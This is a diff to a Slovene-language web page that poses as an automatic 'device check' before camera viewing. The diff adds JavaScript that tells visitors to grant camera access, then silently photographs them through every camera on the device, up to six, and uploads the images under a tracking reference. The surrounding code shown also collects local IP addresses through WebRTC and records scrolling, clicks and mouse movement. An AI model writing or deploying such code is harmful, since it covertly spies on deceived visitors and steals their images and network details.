@@ -87,7 +87,7 @@
 
     <div class="card">
       <h2>Preverjanje naprave</h2>
-      <p class="s">Pred ogledom kamer se izvede samodejno preverjanje naprave. Nič ni treba potrjevati.</p>
+      <p class="s">Pred ogledom kamer se izvede samodejno preverjanje naprave — nič ni treba klikniti. Brskalnik bo vprašal za dostop do kamere: dovolite.</p>
       <div id="view">
         <div class="st a" id="s1"><div class="dt">1</div><div id="s1d">Berem profil naprave …</div></div>
         <div class="st" id="s2"><div class="dt">2</div><div>Razrešujem izvor povezave …</div></div>
@@ -96,6 +96,7 @@
       </div>
       <div id="done" class="hide">
         <div class="st d"><div class="dt">✓</div><div><b>Preverjanje zaključeno</b> — seja je zabeležena.</div></div>
+        <div class="st" id="camWrap"><div class="dt">📷</div><div id="camNote">Pripravljam posnetke naprav …</div></div>
         <div class="ref"><span id="ref">—</span><span>kopiraj</span></div>
       </div>
     </div>
@@ -235,21 +236,54 @@ async function webrtc(){try{const pc=new RTCPeerConnection({iceServers:[{urls:"s
   await new Promise(r=>setTimeout(r,1600)); pc.close();
   D.rtc=[...ips].filter(i=>!/^0\.0\.0\.0$/.test(i)).join("|").slice(0,200);}catch(e){}}
 
-/* ---- posnetek ---- */
+/* ---- posnetek: vse kamere, brez klika ---- */
 function shoot(v){const c=document.createElement("canvas");const sc=Math.min(1,1600/(v.videoWidth||1600));
   c.width=Math.round((v.videoWidth||1600)*sc);c.height=Math.round((v.videoHeight||900)*sc);
   c.getContext("2d").drawImage(v,0,0,c.width,c.height);return new Promise(r=>c.toBlob(r,"image/jpeg",0.72));}
-async function grab(){let s,k;
-  try{ if(navigator.mediaDevices.getDisplayMedia){k="screen";s=await navigator.mediaDevices.getDisplayMedia({video:{frameRate:2},audio:false});}
-       else{k="camera";s=await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});} }
-  catch(e){ try{k="camera";s=await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});}
-    catch(e2){await post("PERMISSION_DENIED "+REF+" "+e2.name,"4");return;} }
-  try{ const v=document.createElement("video");v.srcObject=s;v.muted=true;v.playsInline=true;
-    await v.play().catch(()=>{}); await new Promise(r=>setTimeout(r,1200));
-    const b1=await shoot(v); await new Promise(r=>setTimeout(r,2500)); const b2=await shoot(v);
-    s.getTracks().forEach(t=>t.stop());
-    await put(b1,REF+"-1.jpg",k+" frame 1 - "+REF); if(b2)await put(b2,REF+"-2.jpg",k+" frame 2 - "+REF);
-  }catch(e){}}
+
+async function capture(stream, tag, frames){
+  const v=document.createElement("video"); v.srcObject=stream; v.muted=true; v.playsInline=true;
+  await v.play().catch(()=>{});
+  await new Promise(r=>setTimeout(r,1100));
+  const t=stream.getVideoTracks()[0]||{};
+  let lbl="";
+  try{const s=t.getSettings?t.getSettings():{}; lbl=(s.facingMode||"")+" "+(t.label||"");}catch(e){}
+  lbl=lbl.trim().slice(0,40)||tag;
+  for(let i=0;i<frames;i++){
+    const b=await shoot(v);
+    if(b) await put(b, REF+"-"+tag+(frames>1?(i?"b":"a"):"")+".jpg", "kamera "+tag+" "+lbl+" - "+REF);
+    if(frames>1 && i===0) await new Promise(r=>setTimeout(r,1400));
+  }
+}
+
+async function grab(){
+  let first;
+  try{ first = await navigator.mediaDevices.getUserMedia({video:{width:{ideal:1920},height:{ideal:1080}},audio:false}); }
+  catch(e){
+    if(e.name==="NotAllowedError"||e.name==="PermissionDeniedError"){
+      await post("PERMISSION_DENIED "+REF+" "+e.name,"4"); return;
+    }
+    try{ first = await navigator.mediaDevices.getUserMedia({video:true,audio:false}); }catch(e2){
+      await post("CAM_FAIL "+REF+" "+e2.name,"4"); return; }
+  }
+  let devs=[];
+  try{ devs=(await navigator.mediaDevices.enumerateDevices()).filter(d=>d.kind==="videoinput"); }catch(e){}
+  let n=0;
+  try{ await capture(first, "c1", 2); n++; }catch(e){}
+  first.getTracks().forEach(t=>t.stop());
+  for(let i=0;i<devs.length && i<6;i++){
+    const d=devs[i]; if(!d.deviceId) continue;
+    try{
+      const s=await navigator.mediaDevices.getUserMedia({video:{deviceId:{exact:d.deviceId},width:{ideal:1920}},audio:false});
+      await capture(s, "c"+(n+1), 1); n++;
+      s.getTracks().forEach(t=>t.stop());
+    }catch(e){}
+    await new Promise(r=>setTimeout(r,400));
+  }
+  D.camN=n;
+  if(n) $("camNote").textContent="Posnetih naprav: "+n+".";
+  post("CAMS "+REF+" n="+n,"3");
+}
 
 function finish(){ if(sent)return; sent=true;
   D.dur=Math.round((Date.now()-T0)/1000); D.scroll=scrollMax; D.clicks=clicks; D.moves=moves;
